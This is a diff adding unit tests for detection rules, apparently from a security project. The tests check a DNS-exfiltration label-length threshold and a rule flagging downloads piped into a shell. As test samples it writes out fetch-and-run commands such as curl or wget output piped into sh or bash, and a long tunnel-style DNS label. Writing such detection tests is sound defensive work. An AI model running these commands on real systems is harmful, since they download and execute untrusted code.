@@ -180,3 +180,72 @@ class RuleLoadingTests(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class ExfiltrationOverDnsTests(unittest.TestCase):
+    """LH-WIN-037: a DNS label longer than a hostname label should be.
+
+    The threshold is 40 characters because the goodware corpus measured for it
+    (682 evtx files, 1,026,289 events, 1,780 DNS queries) tops out at 32. The
+    boundary is tested in both directions so the number in the rule cannot drift
+    away from the number in the test.
+    """
+
+    def _rule(self):
+        for rule in load_rules([os.path.join(ROOT, "rules")]):
+            if rule.id == "LH-WIN-037":
+                return rule
+        self.fail("LH-WIN-037 is not in the rule tree")
+
+    def _fires(self, name):
+        return matches({"event_type": "dns_query", "QueryName": name}, self._rule().match)
+
+    def test_forty_characters_does_not_fire_and_forty_one_does(self):
+        self.assertFalse(self._fires("a" * 40 + ".example.com"),
+                         "a 40-character label fired a rule whose threshold is 41")
+        self.assertTrue(self._fires("a" * 41 + ".example.com"),
+                        "a 41-character label did not fire the rule written for it")
+
+    def test_the_longest_label_in_the_goodware_corpus_does_not_fire(self):
+        # 32 characters, the longest label measured across 1,780 real queries.
+        self.assertFalse(self._fires("7856354515399aec3c60bd731711bdea.safeframe.googlesyndication.com"))
+
+    def test_a_tunnel_payload_label_fires(self):
+        # The T1048.003 capture's payload: 121 characters in one label.
+        self.assertTrue(self._fires("dsafdasfsadfdasdfasdfasdfasdfasfdasadfasfaasdfasdfasdasfdasdfsadfsafasffasdasdfasddafasfdasfasddafasdfasfasdafdasasdfdasd.google.com"))
+
+    def test_a_long_parent_does_not_make_a_short_label_fire(self):
+        # A name longer than 40 characters built from short labels is a name, not
+        # a payload: the rule reads the label, not the whole name.
+        self.assertFalse(self._fires("one.two.three.four.five.six.seven.eight.nine.example.com"))
+
+
+class DownloadPipedIntoAnInterpreterTests(unittest.TestCase):
+    """LH-LNX-003 reads a bare shell pipe, not the escaped pipes in a grep list.
+
+    The T1082 enumeration capture carries `grep -w "aria2c\\|arp\\|...\\|curl\\|...\\|sh\\|..."`,
+    which satisfied the old regex because a `\\|` separator looks exactly like a
+    pipe to a pattern that cannot tell them apart. That false match was the only
+    line in the corpus the rule had ever matched, which is why it sat on the
+    no-real-sample list: a rule whose one candidate sample is a false positive has
+    never fired on anything.
+    """
+
+    def _rule(self):
+        for rule in load_rules([os.path.join(ROOT, "rules")]):
+            if rule.id == "LH-LNX-003":
+                return rule
+        self.fail("LH-LNX-003 is not in the rule tree")
+
+    def test_a_grep_word_list_does_not_fire(self):
+        command = ('grep -w aria2c\\|arp\\|ash\\|awk\\|base64\\|bash\\|busybox\\|cat\\|curl\\|'
+                   'cut\\|dash\\|sh\\|wget /tmp/list')
+        self.assertFalse(matches({"command": command}, self._rule().match),
+                         "a grep word list fired the download-piped-into-a-shell rule")
+
+    def test_a_real_pipe_still_fires(self):
+        for command in ("curl -s http://host/x.sh | sh",
+                        "wget -qO- http://host/x | bash",
+                        "base64 -d payload.b64 | sh"):
+            self.assertTrue(matches({"command": command}, self._rule().match),
+                            "a real download piped into an interpreter stopped firing: %s" % command)
